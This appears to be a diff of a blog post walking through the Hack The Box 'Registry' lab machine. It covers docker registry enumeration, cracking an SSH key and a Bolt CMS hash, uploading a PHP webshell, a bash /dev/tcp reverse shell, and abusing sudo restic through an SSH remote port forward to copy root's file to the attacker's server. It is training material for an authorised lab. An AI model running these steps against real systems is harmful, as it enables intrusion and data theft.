@@ -2,21 +2,22 @@
 layout: single
 title: "HTB: Registry"
 tags: ["Hack The Box"]
+archive_note: "Original notes from an authorised training lab. Tool versions and challenge environments may have changed."
 ---
 Registry was one of my favourite machines because it challenged me to think differently about firewall restrictions.
 
-# Overview
-  
+## Overview
+
   ![](/img/HTBRegistry/infocard.PNG)
-  
+
   Registry is one of my favourite machines to date. It required me to think about problems in a different way to overcome restrictions placed on the machine by the firewall. The machine starts with the enumeration and discovery of the docker registry which allows you to access docker images containing important files. You then proceed to a web page to upload a webshell which allows you to upgrade your existing shell to a more privileged user who is able to use the restic command to make a backup of any file on the system.
-  
+
 ## Information Gathering
 
-  We can start by running nmap in order to get an overview of the open ports and services running on those ports. 
-  
-  We get back the following result. 
-  
+  We can start by running nmap in order to get an overview of the open ports and services running on those ports.
+
+  We get back the following result.
+
   ```
   > nmap -sC -sV 10.10.10.159
   Starting Nmap 7.80 ( https://nmap.org ) at 2020-01-10 03:21 EST
@@ -43,18 +44,18 @@ Registry was one of my favourite machines because it challenged me to think diff
   Service detection performed. Please report any incorrect results at https://nmap.org/submit/ .
   Nmap done: 1 IP address (1 host up) scanned in 65.70 seconds
   ```
-  
+
   From the initial scan we aren't presented with a lot of information however we can see a website on port 80/443 and ssh on port 22.
   In addition to this, we can see the commonName is docker.registry.htb. This information will be useful later when we try to gain access to a user.
-  
-  The name of the box paired with the enumerated "docker.registry.htb" link allows us to assume that we may be exploiting docker registry at some stage to complete this box. A quick google search on this topic provides important information about what it is and potential vulnerabilities. 
-  
-  Docker is a platform used by developers for delivering software in packages called containers through the use of OS-level virtualisation. 
-  
-  A docker registry is a storage and distribution system for docker images. Images are stored in repositories which can be accessed to pull images locally for use. An important note regarding docker registry is that by default any user can pull images and use them. 
-  
-  Before beginning our attempt to get user we should also run dirbuster. Dirbuster is a tool used to enumerate websites through brute force and will discover any pages of interest. 
-  
+
+  The name of the box paired with the enumerated "docker.registry.htb" link allows us to assume that we may be exploiting docker registry at some stage to complete this box. A quick google search on this topic provides important information about what it is and potential vulnerabilities.
+
+  Docker is a platform used by developers for delivering software in packages called containers through the use of OS-level virtualisation.
+
+  A docker registry is a storage and distribution system for docker images. Images are stored in repositories which can be accessed to pull images locally for use. An important note regarding docker registry is that by default any user can pull images and use them.
+
+  Before beginning our attempt to get user we should also run dirbuster. Dirbuster is a tool used to enumerate websites through brute force and will discover any pages of interest.
+
   ```
   Dir found: / - 200
   Dir found: /install/ - 200
@@ -159,27 +160,27 @@ Registry was one of my favourite machines because it challenged me to think diff
   ```
 
   This scan resulted in a huge number of web pages however most have returned a 403 error. This error message means that the page exists and is active however we do not have the right permissions to view it. This will however be important for later on in the box when we gain user level access.
-  
+
 ## Getting the First User
-  
-  A quick search of google for "docker registry exploits" reveals [this website](https://www.notsosecure.com/anatomy-of-a-hack-docker-registry/) which guides the reader through the steps for pulling docker images onto their system. 
-  
+
+  A quick search of google for "docker registry exploits" reveals [this website](https://www.notsosecure.com/anatomy-of-a-hack-docker-registry/) which guides the reader through the steps for pulling docker images onto their system.
+
   Using the knowledge of the commonName found in the nmap scan we can start by adding ```docker.registry.htb 10.10.10.159``` to our /etc/hosts file. The hosts file is used to translate hostnames into IP addresses and is necessary for this box.
-  
-  Following the guide we start by going to the ```docker.registry.htb/v2/``` URL and are brought to a login page. 
- 
+
+  Following the guide we start by going to the ```docker.registry.htb/v2/``` URL and are brought to a login page.
+
   ![](/img/HTBRegistry/loginpage.PNG)
-  
-  We haven't found any credentials during enumeration, so we start by testing some default credentials that might work. 
+
+  We haven't found any credentials during enumeration, so we start by testing some default credentials that might work.
   Eventually the username "admin" and password "admin" is successful.
- 
+
   Following the guide further we can navigate to the next URL which is ```docker.registry.htb/v2/_catalog```.
   Here we are presented with the word "bolt-image".
- 
+
   As stated in the guide, we now need to go to ```docker.registry.htb/v2/bolt-image/tags/list#``` which presents us with the "latest" tag which we can use to navigate to the final URL which allows us to download the "latest" file. ```docker.registry.htb/v2/bolt-image/manifests/latest```
- 
-  At the top of this file we are given a series of lines which are titled "blobSum" and each have a sha256 string associated with them. 
- 
+
+  At the top of this file we are given a series of lines which are titled "blobSum" and each have a sha256 string associated with them.
+
   ```
   {
       "blobSum": "sha256:302bfcb3f10c386a25a58913917257bd2fe772127e36645192fa35e4c6b3c66b"
@@ -212,157 +213,157 @@ Registry was one of my favourite machines because it challenged me to think diff
       "blobSum": "sha256:f476d66f540886e2bb4d9c8cc8c0f8915bca7d387e536957796ea6c2f8e7dfff"
   }
   ```
- 
+
   Navigate to each of the URLs stated in the guide using these sha256 strings replacing the final part for each line.
- 
+
   ```
   docker.registry.htb/v2/bolt-image/blobs/sha256:302bfcb3f10c386a25a58913917257bd2fe772127e36645192fa35e4c6b3c66b
   ```
- 
+
   Download each file that you are prompted to download and open them to be searched through.
-  
+
   There are many files, so I cannot include them all here, but in one of the files you will find an id_rsa private key.
-  
+
   ```
   > john id_rsa
   GkOcz221Ftb3ugog
   ```
-  
-  Cracking this reveals a password however we still don't know what user to use this key on. 
-  
+
+  Cracking this reveals a password however we still don't know what user to use this key on.
+
   Going back to the information gathered from dirbuster we know of the bolt directory. We can assume that bolt might be a user on the system.
-  
+
   We can then ssh into the bolt user with the following command.
-  
+
   ```
   > ssh -i id_rsa bolt@10.10.10.159
   ```
-  
+
   Now submit the user.txt file.
- 
+
 ## Further Enumeration
 
   Once inside the system we need to begin our enumeration for how to proceed. Based on our prior enumeration we know that many files exist within the bolt directory, so we will start our enumeration there.
-  
-  Navigating to ```var/www/html``` reveals a file titled "backup.php". This file has a line that references the URL "backup.registry.htb/bolt/bolt". 
-  
+
+  Navigating to ```var/www/html``` reveals a file titled "backup.php". This file has a line that references the URL "backup.registry.htb/bolt/bolt".
+
   To access this we need to go back to our hosts file in the etc folder and change "docker.registry.htb" to "backup.registry.htb".
-  
+
   When we go to this site we are brought to a login page. Default credentials and user credentials don't work here so we need to enumerate some more to find what we need.
-  
+
   ![](/img/HTBRegistry/boltlogin.PNG)
-  
-  Within the html directory there is a folder named bolt. Opening this reveals multiple new folders one of which is titled "database". 
+
+  Within the html directory there is a folder named bolt. Opening this reveals multiple new folders one of which is titled "database".
   Looking within the database folder reveals a bolt.db file.
-  The encrypted credentials for this webpage are stored within the folder. 
-  Searching through this file gives us a line that says 
-  
+  The encrypted credentials for this webpage are stored within the folder.
+  Searching through this file gives us a line that says
+
   ```
   admin$2y$10$e.ChUytg9SrL7AsboF2bX.wWKQ1LkS5Fi3/Z0yYD86.P5E9cpY7PK
   ```
-  
+
   We can assume that this is the username for the login and the encrypted password.
-  
+
   This is easily verifiable using john to crack the password which reveals the password "strawberry".
-  
+
   ```
   > john hash.txt
   strawberry
   ```
 
   We can now use the username "admin" and password "strawberry" to log into that website.
-  
+
   ![](/img/HTBRegistry/boltwebsite.PNG)
-  
+
 ## Getting the Second User
 
   The next stage in this box is to gain access to another user with greater privileges. On this website we can see 2 areas of interest.
-  
-  The first is the file management tab which allows for the uploading of files. 
-  
+
+  The first is the file management tab which allows for the uploading of files.
+
   ![](/img/HTBRegistry/fileupload.PNG)
-  
+
   The second is the config file which determines what types of files can be uploaded.
-  
+
   ![](/img/HTBRegistry/config.PNG)
-  
-  Luckily, we have access to edit this config file allowing us to upload any file we wish. 
-  
-  Before we edit this to allow a file type and upload it we need to first locate what it is we want to upload. We need to try to gain access to some kind of shell which will let us execute commands as the new user. 
-  
-  A google search for webshells leads us to a php exploit file named "whitewinterwolf php webshell". 
-  
-  In the config file pictured above add "php," into the file then proceed to the file upload button to upload the webshell. 
-  You can then navigate to the webshell.php page. 
-  
+
+  Luckily, we have access to edit this config file allowing us to upload any file we wish.
+
+  Before we edit this to allow a file type and upload it we need to first locate what it is we want to upload. We need to try to gain access to some kind of shell which will let us execute commands as the new user.
+
+  A google search for webshells leads us to a php exploit file named "whitewinterwolf php webshell".
+
+  In the config file pictured above add "php," into the file then proceed to the file upload button to upload the webshell.
+  You can then navigate to the webshell.php page.
+
   ![](/img/HTBRegistry/webshell.PNG)
-  
-  Now that we have a webshell allowing us to execute commands we need to get a more permanent solution by spawning a reverse shell. 
+
+  Now that we have a webshell allowing us to execute commands we need to get a more permanent solution by spawning a reverse shell.
   I attempted to listen for a shell from my local computer and send it from the webshell however the firewall was blocking it so instead I had to upgrade my existing shell as the user Bolt.
-  
+
   On bolt, I setup a listener with the following command.
-  
+
   ```
   nc -lvnp 1234
   ```
-  
-  I then sent the reverse shell using a bash command that can be found when searching reverse shell cheatsheet. 
-  
+
+  I then sent the reverse shell using a bash command that can be found when searching reverse shell cheatsheet.
+
   ```
   /bin/bash -c 'bash -i >& /dev/tcp/127.0.0.1/1234 0>&1'
   ```
-  
-  The reason for using 127.0.0.1 here is because we are upgrading an internal user rather than sending it to our own ip like we usually would. 
-  
+
+  The reason for using 127.0.0.1 here is because we are upgrading an internal user rather than sending it to our own ip like we usually would.
+
   We have now gained a shell as the user www-data.
 
 ## Getting Root
- 
-  When first getting into a new shell its always good to run ```sudo -l``` to identify if you are able to run any commands as sudo. In this case it is the restic command outputted by this that will be our path to root. 
-  
+
+  When first getting into a new shell its always good to run ```sudo -l``` to identify if you are able to run any commands as sudo. In this case it is the restic command outputted by this that will be our path to root.
+
   ```
   >sudo -l
   /usr/bin/restic backup -r rest*
   ```
 
-  Restic is an application that allows you to backup files to a location which can then be accessed at a later time. 
-  As we have access to run restic as root we can access any file on the system including the root.txt file. As you have access to this you could access any file on the system however for the purposes of HackTheBox we only need the .txt file.
-  
-  The process for this involves creating a repository on our local system to backup the file to and opening a rest server so that when we execute the command as www-data it can see the repository to backup the file to. We also need to create an ssh port forward in order to transfer the information without being blocked by the firewall. 
+  Restic is an application that allows you to backup files to a location which can then be accessed at a later time.
+  As we have access to run restic as root we can access any file on the system including the root.txt file. As you have access to this you could access any file on the system however for the purposes of Hack The Box we only need the .txt file.
+
+  The process for this involves creating a repository on our local system to backup the file to and opening a rest server so that when we execute the command as www-data it can see the repository to backup the file to. We also need to create an ssh port forward in order to transfer the information without being blocked by the firewall.
 
   We start by creating the restic repository with the command. When it asks for a password just set it as 123.
-  
+
   ```
   > sudo restic init --repo /tmp/restic
   ```
-  
+
   We then open the server so that www-data can backup to it.
-  
+
   ```
   > rest-server --no-auth --listen 0.0.0.0:8001
   ```
-  
+
   Now to create the port forward we need to add the -R flag to our ssh command where we log into the system as the user bolt. the -R flag stands for Remote Forwarding.
-  
+
   ```
   > ssh -R 8001:10.10.16.82:8001 -i id_rsa bolt@10.10.10.159
   ```
-  
-  Now that we have the restic repository, server and ssh port forward in place we only need to perform the actual backup on the www-data user. 
-  
+
+  Now that we have the restic repository, server and ssh port forward in place we only need to perform the actual backup on the www-data user.
+
   ```
   > echo 123 >/tmp/r
   > sudo /usr/bin/restic backup -r rest:http://127.0.0.1:8001/ -p r /root/root.txt
   ```
-  
-  We echo 123 into the r file as this is the password used for the repository we are backing up to. 
-  
+
+  We echo 123 into the r file as this is the password used for the repository we are backing up to.
+
   You can now go onto your local system and you should see the snapshot when you use the following command which you can then use to restore.
-  
+
   ```
   restic -r /tmp/restic snapshots
   restic -r /tmp/restic restore 26c695b7 --target .
   ```
-  
+
   You can now read root.txt
 
